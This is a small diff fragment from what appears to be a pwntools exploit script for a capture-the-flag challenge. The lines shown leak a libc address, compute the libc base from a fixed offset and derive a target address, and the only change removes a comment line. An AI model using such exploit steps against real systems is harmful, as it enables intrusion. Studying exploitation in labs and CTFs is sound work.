@@ -23,7 +23,6 @@ leaklibc = u64(r.recv(6).ljust(8,b'\x00'))          # 接收 6 bytes 的位址�
 
 libcbase = leaklibc - 0x21ace0
 
-# -----------------------------
 r.sendlineafter(b'> ',b'a')
 
 password = libcbase + 0x435d0
